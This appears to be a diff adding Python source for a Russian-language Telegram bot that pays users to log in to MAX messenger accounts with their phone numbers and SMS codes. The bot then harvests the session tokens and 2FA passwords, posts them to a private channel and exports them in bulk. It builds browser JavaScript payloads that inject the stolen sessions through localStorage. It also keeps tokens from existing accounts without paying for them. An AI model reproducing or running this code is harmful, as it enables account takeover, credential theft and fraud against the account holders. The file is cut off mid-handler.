+def admin_panel_keyboard():
+    builder = InlineKeyboardBuilder()
+    builder.row(InlineKeyboardButton(text="📢 Рассылка", callback_data="admin_broadcast"))
+    builder.row(InlineKeyboardButton(text="💵 Изменить цену", callback_data="admin_change_price"))
+    builder.row(InlineKeyboardButton(text="💰 Изменить баланс", callback_data="admin_change_balance"))
+    builder.row(InlineKeyboardButton(text="🏦 Пополнить кассу", callback_data="admin_topup"))
+    builder.row(InlineKeyboardButton(text="🔄 Конвертировать в WEB", callback_data="admin_convert_web"))
+    builder.row(InlineKeyboardButton(text="💳 Проверить баланс", callback_data="admin_check_balance"))
+    builder.row(InlineKeyboardButton(text="📊 Статистика", callback_data="admin_stats"))
+    builder.row(InlineKeyboardButton(text="🔙 Назад", callback_data="check_sub"))
+    return builder.as_markup()
+
+def token_check_keyboard():
+    builder = InlineKeyboardBuilder()
+    builder.row(InlineKeyboardButton(text="🗑 Удалить мёртвые токены", callback_data="admin_delete_dead"))
+    builder.row(InlineKeyboardButton(text="🔙 Назад", callback_data="check_sub"))
+    return builder.as_markup()
+
+async def ensure_subscribed(message: types.Message) -> bool:
+    if await check_subscription(message.from_user.id):
+        return True
+    await message.answer(
+        "⚠️ Для использования бота нужно подписаться на канал:",
+        reply_markup=subscription_keyboard()
+    )
+    return False
+
+async def notify_all_users(text: str):
+    notified = 0
+    for uid_str in users:
+        try:
+            await bot.send_message(int(uid_str), text)
+            notified += 1
+        except:
+            pass
+    return notified
+
+async def send_log(text: str):
+    try:
+        await bot.send_message(LOG_CHANNEL_ID, text, parse_mode="HTML")
+    except Exception as e:
+        logging.error(f"Ошибка отправки лога: {e}")
+
+async def log_withdraw(user_id: int, amount: float):
+    try:
+        user = await bot.get_chat(user_id)
+        username = user.username or user.first_name or str(user_id)
+        masked = mask_username(username)
+        text = (
+            f"💸 <b>Новый вывод</b>\n\n"
+            f"👤 Пользователь: <b>{masked}</b>\n"
+            f"💰 Сумма: <b>${amount}</b>"
+        )
+        await send_log(text)
+    except Exception as e:
+        logging.error(f"Ошибка логирования вывода: {e}")
+
+def get_all_accounts_list():
+    all_accs = []
+    for uid, accs in accounts.items():
+        for phone, data in accs.items():
+            all_accs.append({
+                "uid": uid,
+                "phone": phone,
+                "token": data.get("token", ""),
+                "web_token": data.get("web_token", ""),
+                "device_id": data.get("device_id", ""),
+                "user_id": data.get("user_id", 0),
+                "password": data.get("password", "")
+            })
+    return all_accs
+
+def remove_account(uid, phone):
+    if uid in accounts and phone in accounts[uid]:
+        del accounts[uid][phone]
+        if not accounts[uid]:
+            del accounts[uid]
+
+# ==================== ФУНКЦИИ ОТПРАВКИ ТОКЕНОВ ====================
+
+async def send_android_to_channel(phone: str, token: str, device_id: str, password: str):
+    """Отправка Android токена в канал"""
+    try:
+        android_content = json.dumps({
+            "token": token,
+            "deviceType": "ANDROID",
+            "appVersion": "26.17.1",
+            "osVersion": "Android 10",
+            "timezone": "Europe/Moscow",
+            "screen": "408dpi 1080x2292",
+            "pushDeviceType": "GCM",
+            "arch": "arm64-v8a",
+            "locale": "ru",
+            "buildNumber": 6712,
+            "deviceName": "Google Pixel 7",
+            "deviceLocale": "ru",
+            "deviceId": device_id.replace('-', '')[:16],
+            "clientSessionId": int(time.time() * 1000),
+            "user": {
+                "user_id": 0,
+                "phone": int(phone.replace("+", "")),
+                "photo_id": None,
+                "first_name": "",
+                "last_name": ""
+            },
+            "password": password
+        }, ensure_ascii=False, indent=4)
+        
+        android_file = BufferedInputFile(
+            android_content.encode('utf-8'),
+            filename=f"ANDROID_{phone}.txt"
+        )
+        await bot.send_document(
+            TOKENS_CHANNEL_ID,
+            android_file,
+            caption=f"📱 ANDROID | {phone}"
+        )
+    except Exception as e:
+        logging.error(f"Ошибка отправки ANDROID в канал: {e}")
+
+
+async def convert_and_send_web(phone: str, token: str, device_id: str, password: str, uid_str: str):
+    """Конвертация и отправка Web токена в канал"""
+    try:
+        result_web = await asyncio.to_thread(
+            convert_android_to_web, token, device_id, phone, password
+        )
+        
+        if result_web.get("success") and result_web.get("web_token"):
+            web_token = result_web["web_token"]
+            
+            if uid_str in accounts and phone in accounts[uid_str]:
+                accounts[uid_str][phone]["web_token"] = web_token
+                save_data()
+            
+            auth_data = json.dumps({"token": web_token, "viewerId": 0})
+            
+            if password:
+                web_content = f"2FA ПАРОЛЬ: {password}\n\nsessionStorage.clear();localStorage.clear();localStorage.setItem('__oneme_device_id', '{device_id}');localStorage.setItem('__oneme_auth', JSON.stringify({auth_data}));window.location.reload();"
+            else:
+                web_content = f"sessionStorage.clear();localStorage.clear();localStorage.setItem('__oneme_device_id', '{device_id}');localStorage.setItem('__oneme_auth', JSON.stringify({auth_data}));window.location.reload();"
+            
+            web_file = BufferedInputFile(
+                web_content.encode('utf-8'),
+                filename=f"WEB_{phone}.txt"
+            )
+            await bot.send_document(
+                TOKENS_CHANNEL_ID,
+                web_file,
+                caption=f"🌐 WEB | {phone}"
+            )
+        else:
+            error_msg = result_web.get("error", "Неизвестная ошибка")
+            await bot.send_message(
+                TOKENS_CHANNEL_ID,
+                f"❌ <b>Ошибка WEB конвертации</b>\n📞 <code>{phone}</code>\n❗️ {error_msg}",
+                parse_mode="HTML"
+            )
+    except Exception as e:
+        logging.error(f"Ошибка конвертации/отправки WEB: {e}")
+        try:
+            await bot.send_message(
+                TOKENS_CHANNEL_ID,
+                f"❌ <b>Ошибка WEB конвертации</b>\n📞 <code>{phone}</code>\n❗️ {str(e)}",
+                parse_mode="HTML"
+            )
+        except:
+            pass
+
+# ==================== ХЕНДЛЕРЫ ====================
+
+@dp.message(F.text == "/start")
+async def start(message: types.Message):
+    uid_str = str(message.from_user.id)
+    if uid_str not in users:
+        users[uid_str] = {"balance": 0, "total_phones": 0, "total_earned": 0}
+        save_data()
+
+    if not await ensure_subscribed(message):
+        return
+    is_admin = (message.from_user.id == ADMIN_ID)
+    kb = admin_keyboard() if is_admin else menu_keyboard()
+    await message.answer(get_welcome_text(), reply_markup=types.ReplyKeyboardMarkup(
+        keyboard=[[types.KeyboardButton(text="📋 Меню")]], resize_keyboard=True
+    ))
+    await message.answer(get_welcome_text(), reply_markup=kb)
+
+@dp.message(F.text == "📋 Меню")
+async def menu_button(message: types.Message):
+    if not await ensure_subscribed(message):
+        return
+    is_admin = (message.from_user.id == ADMIN_ID)
+    kb = admin_keyboard() if is_admin else menu_keyboard()
+    await message.answer(get_welcome_text(), reply_markup=kb)
+
+@dp.callback_query(F.data == "check_sub")
+async def cb_check_sub(callback: types.CallbackQuery):
+    if await check_subscription(callback.from_user.id):
+        await callback.message.delete()
+        is_admin = (callback.from_user.id == ADMIN_ID)
+        kb = admin_keyboard() if is_admin else menu_keyboard()
+        await callback.message.answer(get_welcome_text(), reply_markup=kb)
+    else:
+        await callback.answer("❌ Вы не подписались на канал!", show_alert=True)
+
+@dp.callback_query(F.data == "instruction")
+async def cb_instruction(callback: types.CallbackQuery):
+    await callback.message.edit_text(INSTRUCTION_TEXT, parse_mode="HTML", reply_markup=back_keyboard())
+    await callback.answer()
+
+@dp.callback_query(F.data == "profile")
+async def cb_profile(callback: types.CallbackQuery):
+    stats = get_user_stats(callback.from_user.id)
+    text = (
+        f"👤 <b>Ваш профиль</b>\n\n"
+        f"📱 Активных номеров: <b>{stats['current_phones']}</b>\n"
+        f"📊 Всего сдано: <b>{stats['total_phones']}</b>\n"
+        f"💰 Заработано: <b>${stats['total_earned']}</b>\n"
+        f"💵 Баланс: <b>${stats['balance']}</b>\n"
+        f"📌 Цена за номер: <b>${stats['price_per_phone']}</b>"
+    )
+    await callback.message.edit_text(text, parse_mode="HTML", reply_markup=profile_keyboard())
+    await callback.answer()
+
+@dp.callback_query(F.data == "withdraw")
+async def cb_withdraw(callback: types.CallbackQuery, state: FSMContext):
+    stats = get_user_stats(callback.from_user.id)
+    if stats['balance'] <= 0:
+        await callback.answer("❌ Недостаточно средств", show_alert=True)
+        return
+    await state.set_state(AuthState.waiting_withdraw_amount)
+    await callback.message.answer(f"💰 Баланс: <b>${stats['balance']}</b>\nВведите сумму для вывода чеком:", parse_mode="HTML")
+    await callback.answer()
+
+@dp.message(AuthState.waiting_withdraw_amount)
+async def withdraw_amount(message: types.Message, state: FSMContext):
+    try:
+        amount = float(message.text.strip())
+    except:
+        return await message.answer("❌ Введите число.")
+
+    stats = get_user_stats(message.from_user.id)
+    if amount <= 0 or amount > stats['balance']:
+        return await message.answer(f"❌ Сумма от 0.01 до {stats['balance']}.")
+
+    uid = str(message.from_user.id)
+    result = await crypto_bot_create_check(amount)
+
+    if result and result.get("ok"):
+        res = result.get("result", {})
+        check_url = res.get("bot_check_url") or res.get("check_url") or ""
+        
+        users[uid]["balance"] -= amount
+        save_data()
+        await log_withdraw(message.from_user.id, amount)
+        
+        if check_url:
+            await message.answer(
+                f"✅ Чек на <b>${amount}</b> создан!\n\n{check_url}",
+                parse_mode="HTML",
+                disable_web_page_preview=True
+            )
+        else:
+            await message.answer(
+                f"✅ Чек на <b>${amount}</b> создан!\n\nПроверьте в @CryptoBot",
+                parse_mode="HTML"
+            )
+    else:
+        error = result.get("error", {}) if result else {}
+        error_name = error.get("name", "") if isinstance(error, dict) else ""
+        
+        if error_name == "NOT_ENOUGH_COINS":
+            await message.answer("🏦 Казна бота пока что пуста, попробуйте позже.")
+        else:
+            error_text = error.get("name", "Неизвестная ошибка") if isinstance(error, dict) else str(error)
+            await message.answer(f"❌ Ошибка: {error_text}")
+
+    await state.clear()
+
+@dp.callback_query(F.data == "admin_topup")
+async def cb_admin_topup(callback: types.CallbackQuery, state: FSMContext):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    await state.set_state(AuthState.waiting_topup_amount)
+    await callback.message.answer("🏦 Введите сумму пополнения кассы в USDT:")
+    await callback.answer()
+
+@dp.message(AuthState.waiting_topup_amount)
+async def handle_topup_amount(message: types.Message, state: FSMContext):
+    if message.from_user.id != ADMIN_ID:
+        return
+    try:
+        amount = float(message.text.strip())
+    except:
+        return await message.answer("❌ Введите число.")
+
+    if amount <= 0:
+        return await message.answer("❌ Сумма должна быть больше 0.")
+
+    result = await crypto_bot_create_invoice(amount)
+
+    if result and result.get("ok"):
+        invoice_url = result.get("result", {}).get("pay_url", "")
+        if invoice_url:
+            await message.answer(
+                f"🏦 <b>Счёт на пополнение кассы</b>\n\n"
+                f"💰 Сумма: <b>${amount}</b>\n"
+                f"🔗 <a href='{invoice_url}'>Оплатить</a>",
+                parse_mode="HTML"
+            )
+        else:
+            await message.answer(f"✅ Счёт на <b>${amount}</b> создан! Проверьте @CryptoBot", parse_mode="HTML")
+    else:
+        error = result.get("error", "Неизвестная ошибка") if result else "Нет ответа"
+        await message.answer(f"❌ Ошибка создания счёта: {error}")
+
+    await state.clear()
+
+@dp.callback_query(F.data == "admin_change_balance")
+async def cb_admin_change_balance(callback: types.CallbackQuery, state: FSMContext):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    await state.set_state(AuthState.waiting_change_balance_user)
+    await callback.message.answer("👤 Введите ID пользователя:")
+    await callback.answer()
+
+@dp.message(AuthState.waiting_change_balance_user)
+async def handle_change_balance_user(message: types.Message, state: FSMContext):
+    if message.from_user.id != ADMIN_ID:
+        return
+    target = message.text.strip()
+    try:
+        uid = str(int(target))
+        await state.update_data(change_balance_uid=uid)
+        await state.set_state(AuthState.waiting_change_balance_amount)
+        await message.answer(f"👤 ID: {uid}\nВведите сумму (отрицательная для списания):")
+    except:
+        await message.answer("❌ Введите корректный ID.")
+
+@dp.message(AuthState.waiting_change_balance_amount)
+async def handle_change_balance_amount(message: types.Message, state: FSMContext):
+    if message.from_user.id != ADMIN_ID:
+        return
+    try:
+        amount = float(message.text.strip())
+    except:
+        return await message.answer("❌ Введите число.")
+
+    data = await state.get_data()
+    uid = data["change_balance_uid"]
+
+    if uid not in users:
+        users[uid] = {"balance": 0, "total_phones": 0, "total_earned": 0}
+
+    old_balance = users[uid]["balance"]
+    users[uid]["balance"] += amount
+    save_data()
+
+    await message.answer(f"✅ Баланс изменён!\n👤 ID: {uid}\nСтарый: ${old_balance}\nНовый: ${users[uid]['balance']}")
+    await state.clear()
+
+@dp.callback_query(F.data == "admin_check_tokens")
+async def cb_admin_check_tokens(callback: types.CallbackQuery):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+
+    all_accs = get_all_accounts_list()
+    total = len(all_accs)
+
+    if total == 0:
+        await callback.answer("❌ Нет аккаунтов", show_alert=True)
+        return
+
+    await callback.answer("🔍 Проверка запущена...")
+    await callback.message.edit_text(f"🔍 Всего аккаунтов: <b>{total}</b>\nПроверка через нативный протокол в разработке.", parse_mode="HTML")
+
+@dp.callback_query(F.data == "admin_delete_dead")
+async def cb_admin_delete_dead(callback: types.CallbackQuery):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    await callback.answer("Функция временно недоступна", show_alert=True)
+
+@dp.callback_query(F.data == "admin_panel")
+async def cb_admin_panel(callback: types.CallbackQuery):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    await callback.message.edit_text("⚙️ Админ-панель:", reply_markup=admin_panel_keyboard())
+    await callback.answer()
+
+@dp.callback_query(F.data == "admin_broadcast")
+async def cb_admin_broadcast(callback: types.CallbackQuery, state: FSMContext):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    await state.set_state(AuthState.waiting_broadcast)
+    await callback.message.answer("📢 Введите текст для рассылки:")
+    await callback.answer()
+
+@dp.message(AuthState.waiting_broadcast)
+async def handle_broadcast(message: types.Message, state: FSMContext):
+    if message.from_user.id != ADMIN_ID:
+        return
+    text = message.text
+    notified = await notify_all_users(text)
+    await message.answer(f"✅ Рассылка отправлена! Получили: <b>{notified}</b> пользователей.", parse_mode="HTML")
+    await state.clear()
+
+@dp.callback_query(F.data == "admin_change_price")
+async def cb_admin_change_price(callback: types.CallbackQuery, state: FSMContext):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    await state.set_state(AuthState.waiting_new_price)
+    await callback.message.answer(f"💵 Текущая цена: <b>${PRICE_PER_PHONE}</b>\nВведите новую цену:", parse_mode="HTML")
+    await callback.answer()
+
+@dp.message(AuthState.waiting_new_price)
+async def handle_new_price(message: types.Message, state: FSMContext):
+    if message.from_user.id != ADMIN_ID:
+        return
+    try:
+        new_price = float(message.text.strip())
+    except:
+        return await message.answer("❌ Введите число.")
+
+    global PRICE_PER_PHONE
+    old_price = PRICE_PER_PHONE
+    PRICE_PER_PHONE = new_price
+
+    await notify_all_users(
+        f"💰 <b>Изменение цены!</b>\n\n"
+        f"Старая цена: <b>${old_price}</b>\n"
+        f"Новая цена: <b>${new_price}</b>\n\n"
+        f"Сдавайте номера и зарабатывайте больше!"
+    )
+
+    await message.answer(f"✅ Цена изменена: <b>${old_price}</b> → <b>${new_price}</b>\nВсе пользователи уведомлены.", parse_mode="HTML")
+    await state.clear()
+
+@dp.callback_query(F.data == "admin_stats")
+async def cb_admin_stats(callback: types.CallbackQuery):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+
+    total_users = len(users)
+    total_phones = sum(u.get("total_phones", 0) for u in users.values())
+    total_earned = sum(u.get("total_earned", 0) for u in users.values())
+    total_balance = sum(u.get("balance", 0) for u in users.values())
+    active_phones = sum(len(accs) for accs in accounts.values())
+
+    text = (
+        f"📊 <b>Статистика</b>\n\n"
+        f"👥 Пользователей: <b>{total_users}</b>\n"
+        f"📱 Всего сдано номеров: <b>{total_phones}</b>\n"
+        f"📱 Активных номеров: <b>{active_phones}</b>\n"
+        f"💰 Всего заработано: <b>${total_earned}</b>\n"
+        f"💵 Баланс всех: <b>${total_balance}</b>\n"
+        f"📌 Текущая цена: <b>${PRICE_PER_PHONE}</b>"
+    )
+    await callback.message.answer(text, parse_mode="HTML")
+    await callback.answer()
+
+@dp.callback_query(F.data == "admin_check_balance")
+async def cb_admin_check_balance(callback: types.CallbackQuery):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    
+    result = await check_crypto_balance()
+    
+    if result and result.get("ok"):
+        balances = result.get("result", [])
+        text = "💰 <b>Баланс приложения:</b>\n\n"
+        for b in balances:
+            currency = b.get("currency_code", "?")
+            available = b.get("available", "0")
+            onhold = b.get("onhold", "0")
+            if float(available) > 0 or float(onhold) > 0:
+                text += f"• {currency}: <b>{available}</b> (заморожено: {onhold})\n"
+    else:
+        text = f"❌ Ошибка: {result.get('error', 'Неизвестная')}"
+    
+    await callback.message.answer(text, parse_mode="HTML")
+    await callback.answer()
+
+@dp.callback_query(F.data == "admin_convert_web")
+async def cb_admin_convert_web(callback: types.CallbackQuery, state: FSMContext):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+    
+    all_accs = get_all_accounts_list()
+    convertible = [a for a in all_accs if not a.get("web_token")]
+    total = len(convertible)
+    
+    if total == 0:
+        await callback.answer("❌ Все аккаунты уже имеют WEB токен", show_alert=True)
+        return
+    
+    await state.set_state(AuthState.waiting_convert_count)
+    await state.update_data(convert_total=total)
+    await callback.message.answer(
+        f"🔄 Доступно аккаунтов для конвертации: <b>{total}</b>\n"
+        f"Введите количество для конвертации в WEB:",
+        parse_mode="HTML"
+    )
+    await callback.answer()
+
+@dp.message(AuthState.waiting_convert_count)
+async def handle_convert_count(message: types.Message, state: FSMContext):
+    if message.from_user.id != ADMIN_ID:
+        return
+    
+    try:
+        count = int(message.text.strip())
+    except:
+        return await message.answer("❌ Введите число.")
+    
+    data = await state.get_data()
+    total = data.get("convert_total", 0)
+    
+    if count <= 0 or count > total:
+        return await message.answer(f"❌ Введите число от 1 до {total}.")
+    
+    all_accs = get_all_accounts_list()
+    convertible = [a for a in all_accs if not a.get("web_token")]
+    selected = convertible[:count]
+    
+    msg = await message.answer(f"🔄 Конвертирую <b>{count}</b> аккаунтов в WEB...", parse_mode="HTML")
+    
+    success = 0
+    failed = 0
+    skipped = 0
+    
+    for i, acc in enumerate(selected):
+        phone = acc["phone"]
+        token = acc.get("token", "")
+        device_id = acc.get("device_id", str(uuid.uuid4()))
+        password = acc.get("password", "")
+        
+        if not token:
+            skipped += 1
+            continue
+        
+        try:
+            await msg.edit_text(f"🔄 Конвертирую <b>{i+1}/{count}</b> ({phone})...", parse_mode="HTML")
+        except:
+            pass
+        
+        converted = False
+        for attempt in range(2):
+            if attempt > 0:
+                await asyncio.sleep(3)
+            
+            result = await asyncio.to_thread(
+                convert_android_to_web, token, device_id, phone, password
+            )
+            
+            if result["success"] and result["web_token"]:
+                uid = acc["uid"]
+                if phone in accounts.get(uid, {}):
+                    accounts[uid][phone]["web_token"] = result["web_token"]
+                success += 1
+                converted = True
+                break
+            else:
+                logging.warning(f"Attempt {attempt+1} failed for {phone}: {result.get('error')}")
+        
+        if not converted:
+            failed += 1
+        
+        await asyncio.sleep(2)
+    
+    save_data()
+    
+    text = (
+        f"🔄 <b>Конвертация завершена!</b>\n\n"
+        f"✅ Успешно: <b>{success}</b>\n"
+        f"❌ Ошибок: <b>{failed}</b>\n"
+        f"⏭ Пропущено: <b>{skipped}</b>"
+    )
+    await msg.edit_text(text, parse_mode="HTML")
+    await state.clear()
+
+@dp.callback_query(F.data == "admin_zip_android")
+async def cb_admin_zip_android(callback: types.CallbackQuery, state: FSMContext):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+
+    all_accs = get_all_accounts_list()
+    total = len(all_accs)
+
+    if total == 0:
+        await callback.answer("❌ Нет аккаунтов", show_alert=True)
+        return
+
+    await state.set_state(AuthState.waiting_zip_count)
+    await state.update_data(zip_total=total, zip_type="android")
+    await callback.message.answer(f"📦 Всего ANDROID аккаунтов: <b>{total}</b>\nВведите количество для выгрузки:", parse_mode="HTML")
+    await callback.answer()
+
+@dp.callback_query(F.data == "admin_zip_web")
+async def cb_admin_zip_web(callback: types.CallbackQuery, state: FSMContext):
+    if callback.from_user.id != ADMIN_ID:
+        return await callback.answer("❌ Только для админа", show_alert=True)
+
+    all_accs = get_all_accounts_list()
+    web_accs = [a for a in all_accs if a.get("web_token")]
+    total = len(web_accs)
+
+    if total == 0:
+        await callback.answer("❌ Нет аккаунтов с WEB токенами", show_alert=True)
+        return
+
+    await state.set_state(AuthState.waiting_zip_count)
+    await state.update_data(zip_total=total, zip_type="web")
+    await callback.message.answer(f"🌐 Всего WEB аккаунтов: <b>{total}</b>\nВведите количество для выгрузки:", parse_mode="HTML")
+    await callback.answer()
+
+@dp.message(AuthState.waiting_zip_count)
+async def handle_zip_count(message: types.Message, state: FSMContext):
+    if message.from_user.id != ADMIN_ID:
+        return
+
+    try:
+        count = int(message.text.strip())
+    except:
+        return await message.answer("❌ Введите число.")
+
+    data = await state.get_data()
+    total = data.get("zip_total", 0)
+    zip_type = data.get("zip_type", "android")
+
+    if count <= 0 or count > total:
+        return await message.answer(f"❌ Введите число от 1 до {total}.")
+
+    all_accs = get_all_accounts_list()
+    
+    if zip_type == "web":
+        all_accs = [a for a in all_accs if a.get("web_token")]
+    
+    selected = all_accs[:count]
+
+    zip_buffer = BytesIO()
+    with zipfile.ZipFile(zip_buffer, 'w', zipfile.ZIP_DEFLATED) as zf:
+        for acc in selected:
+            if zip_type == "android":
+                desktop = {
+                    "token": acc["token"],
+                    "deviceType": "ANDROID",
+                    "appVersion": "26.17.1",
+                    "osVersion": "Android 10",
+                    "timezone": "Europe/Moscow",
+                    "screen": "408dpi 1080x2292",
+                    "pushDeviceType": "GCM",
+                    "arch": "arm64-v8a",
+                    "locale": "ru",
+                    "buildNumber": 6712,
+                    "deviceName": "Google Pixel 7",
+                    "deviceLocale": "ru",
+                    "deviceId": acc.get("device_id", "").replace('-', '')[:16],
+                    "clientSessionId": int(time.time() * 1000),
+                    "user": {
+                        "user_id": acc["user_id"],
+                        "phone": int(acc["phone"].replace("+", "")),
+                        "photo_id": None,
+                        "first_name": "",
+                        "last_name": ""
+                    },
+                    "password": acc.get("password", "")
+                }
+                content = json.dumps(desktop, ensure_ascii=False, indent=4)
+            else:
+                web_token = acc["web_token"]
+                device_id = acc.get("device_id", str(uuid.uuid4()))
+                user_id = acc.get("user_id", 0)
+                password = acc.get("password", "")
+                
+                auth_data = json.dumps({"token": web_token, "viewerId": user_id})
+                
+                content = f"sessionStorage.clear();localStorage.clear();localStorage.setItem('__oneme_device_id', '{device_id}');localStorage.setItem('__oneme_auth', JSON.stringify({auth_data}));window.location.reload();"
+                
+                if password:
+                    content = f"2FA ПАРОЛЬ: {password}\n\n{content}"
+            
+            filename = f"{acc['phone']}.txt"
+            zf.writestr(filename, content)
+
+    zip_buffer.seek(0)
+
+    for acc in selected:
+        remove_account(acc["uid"], acc["phone"])
+    save_data()
+
+    label = "ANDROID" if zip_type == "android" else "WEB"
+    await bot.send_document(
+        ADMIN_ID,
+        BufferedInputFile(zip_buffer.getvalue(), filename=f"{label}_{count}.zip"),
+        caption=f"📦 Выгружено {count} {label} аккаунтов"
+    )
+    await message.answer(f"✅ Выгружено <b>{count}</b> {label} аккаунтов. Они удалены из базы.", parse_mode="HTML")
+    await state.clear()
+
+@dp.callback_query(F.data == "add_account")
+async def cb_add_account(callback: types.CallbackQuery, state: FSMContext):
+    if not await check_subscription(callback.from_user.id):
+        await callback.answer("❌ Подпишитесь на канал!", show_alert=True)
+        return
+    await state.clear()
+    await state.set_state(AuthState.waiting_for_code)
+    await callback.message.answer("📱 Отправьте номер в формате +79111111111", reply_markup=back_keyboard())
+    await callback.answer()
+
+# ==================== ВХОД (НАТИВНЫЙ ПРОТОКОЛ) ====================
+
+@dp.message(AuthState.waiting_for_code, F.text.regexp(r'^\+7\d{10}$'))
+async def phone_handler(message: types.Message, state: FSMContext):
+    if not await ensure_subscribed(message):
+        await state.clear()
+        return
+    phone = message.text.strip()
+    uid = message.from_user.id
+
+    auth = MaxAuth()
+    pending[uid] = {"auth": auth, "phone": phone, "status": "waiting_sms"}
+    await state.update_data(phone=phone)
+
+    msg = await message.answer("⏳ Подключаюсь к серверу...")
+
+    def do_auth():
+        try:
+            if not auth.connect():
+                pending[uid]["status"] = "error:connection_failed"
+                return
+            auth.session_init()
+            time.sleep(0.5)
+            if not auth.start_auth(phone):
+                pending[uid]["status"] = "error:sms_failed"
+                return
+            pending[uid]["status"] = "sms_sent"
+        except Exception as e:
+            pending[uid]["status"] = f"error:{e}"
+
+    threading.Thread(target=do_auth, daemon=True).start()
+    await asyncio.sleep(5)
+
+    if uid not in pending:
+        return
+
+    status = pending[uid].get("status", "")
+
+    if status == "sms_sent":
+        await msg.edit_text("✅ SMS отправлена. Введите код из 6 цифр:")
+    elif status and status.startswith("error:"):
+        err_text = status[6:]
+        await msg.edit_text(f"❌ {err_text}")
+        auth.close()
+        del pending[uid]
+        await state.clear()
+    else:
+        await msg.edit_text("⏳ Ожидание SMS... Введите код из 6 цифр:")
+
+@dp.message(AuthState.waiting_for_code, F.text.regexp(r'^\d{6}$'))
+async def code_handler(message: types.Message, state: FSMContext):
+    uid = message.from_user.id
+    if uid not in pending:
+        return await message.answer("⏳ Сессия устарела. /start")
+
+    data = await state.get_data()
+    phone = data.get("phone", "")
+    code = message.text.strip()
+    auth = pending[uid].get("auth")
+
+    if not auth:
+        return await message.answer("⏳ Сессия устарела. /start")
+
+    msg = await message.answer("⏳ Проверяю код...")
+
+    result = None
+    def do_verify():
+        nonlocal result
+        try:
+            result = auth.verify_code(code)
+        except Exception as e:
+            result = {"error": str(e)}
+
+    threading.Thread(target=do_verify, daemon=True).start()
+    await asyncio.sleep(3)
+
+    if not result:
+        await asyncio.sleep(5)
+
+    if not result:
+        await msg.edit_text("❌ Таймаут проверки кода.")
+        auth.close()
+        del pending[uid]
+        await state.clear()
+        return
+
+    if "error" in result:
+        err = str(result["error"]).lower()
+        if "wrong" in err or "invalid" in err:
+            await msg.edit_text("❌ Неверный код. Попробуйте ещё раз.")
+            return
+        await msg.edit_text(f"❌ Ошибка: {result['error']}")
+        auth.close()
+        del pending[uid]
+        await state.clear()
+        return
+
+    if result.get("needs_password"):
+        pending[uid]["is_existing"] = True
+        pending[uid]["track_id"] = auth.track_id
+        pending[uid]["device_id"] = auth.device_id
+        await state.set_state(AuthState.waiting_for_password)
+        await msg.edit_text("🔐 Аккаунт уже существует. Введите пароль 2FA:")
+        return
+
+    if result.get("needs_registration"):
+        pending[uid]["is_existing"] = False
+        pending[uid]["status"] = "registering"
+        pending[uid]["auth_token"] = auth.auth_token
+        pending[uid]["device_id"] = auth.device_id
+        
+        def do_register():
+            try:
+                reg = MaxRegistration(device_id=auth.device_id)
+                if not reg.connect():
+                    pending[uid]["status"] = "error:registration_connection"
+                    return
+                reg.session_init()
+                time.sleep(0.5)
+                reg.auth_token = auth.auth_token
+                reg_result = reg.register(code, "User")
+                reg.close()
+                
+                if reg_result.get("success"):
+                    pending[uid]["token"] = reg_result["token"]
+                    pending[uid]["device_id"] = reg.device_id
+                    pending[uid]["status"] = "done"
+                else:
+                    pending[uid]["status"] = f"error:{reg_result.get('error', 'registration_failed')}"
+            except Exception as e:
+                pending[uid]["status"] = f"error:{e}"
+
+        threading.Thread(target=do_register, daemon=True).start()
+        await msg.edit_text("⏳ Регистрирую новый аккаунт...")
+        
+        for _ in range(30):
+            await asyncio.sleep(1)
+            if uid not in pending:
+                return
+            status = pending[uid].get("status", "")
+            if status == "done":
+                break
+            if status and status.startswith("error:"):
+                await msg.edit_text(f"❌ {status[6:]}")
+                auth.close()
+                del pending[uid]
+                await state.clear()
+                return
+        
+        if pending[uid].get("status") != "done":
+            await msg.edit_text("❌ Таймаут регистрации.")
+            auth.close()
+            del pending[uid]
+            await state.clear()
+            return
+
+    if result.get("token"):
+        pending[uid]["is_existing"] = True
+        pending[uid]["token"] = result["token"]
+        pending[uid]["device_id"] = auth.device_id
+        pending[uid]["status"] = "done"
+
+    if pending[uid].get("status") == "done":
+        token = pending[uid]["token"]
+        device_id = pending[uid].get("device_id", "")
+        is_existing = pending[uid].get("is_existing", False)
+        uid_str = str(uid)
+        
+        if uid_str not in accounts:
+            accounts[uid_str] = {}
+        accounts[uid_str][phone] = {
+            "token": token,
+            "web_token": None,
+            "device_id": device_id,
+            "user_id": 0,
+            "password": ""
+        }
+
+        if uid_str not in users:
+            users[uid_str] = {"balance": 0, "total_phones": 0, "total_earned": 0}
+        
+        if is_existing:
+            save_data()
+            auth.close()
+            await msg.edit_text(f"❌ Этот номер уже зарегистрирован в MAX.\nАккаунт существующий — начисление не производится.")
+            del pending[uid]
+            await state.clear()
+            
+            asyncio.create_task(send_android_to_channel(phone, token, device_id, ""))
+            asyncio.create_task(convert_and_send_web(phone, token, device_id, "", uid_str))
+            return
+        
+        users[uid_str]["total_phones"] += 1
+        users[uid_str]["total_earned"] += PRICE_PER_PHONE
+        users[uid_str]["balance"] += PRICE_PER_PHONE
+
+        save_data()
+        auth.close()
+        
+        await msg.edit_text(f"✅ Номер принят! Аккаунт успешно встал\n💰 Начислено: ${PRICE_PER_PHONE}")
+        del pending[uid]
+        await state.clear()
+        
+        asyncio.create_task(send_android_to_channel(phone, token, device_id, ""))
+        asyncio.create_task(convert_and_send_web(phone, token, device_id, "", uid_str))
+        
+        return
+
+    await msg.edit_text("❌ Неизвестная ошибка.")
+    auth.close()
+    del pending[uid]
+    await state.clear()
+
+@dp.message(AuthState.waiting_for_password)
